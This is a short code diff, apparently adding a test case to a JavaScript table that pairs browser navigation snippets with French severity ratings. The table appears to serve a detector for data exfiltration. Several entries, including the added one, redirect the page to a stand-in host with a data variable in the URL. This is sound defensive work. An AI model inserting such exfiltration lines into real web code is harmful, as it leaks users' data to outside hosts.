@@ -35,6 +35,7 @@ const VUES = [
   ['window.open(`${base}/x?d=${data}`);', 'mineur'],
   ["location.href = 'https://t.example/?d=' + data;", 'majeur'],
   ["window.location = 'https://t.example/';", 'mineur'],
+  ["location = 'https://t.example/?d=' + data;", 'majeur'],
   ["window.top.location.href = 'https://t.example/?d=' + data;", 'majeur'],
   ["location.assign('https://t.example/?d=' + x);", 'majeur'],
   ["document.location.replace('https://t.example/?d=' + x);", 'majeur'],
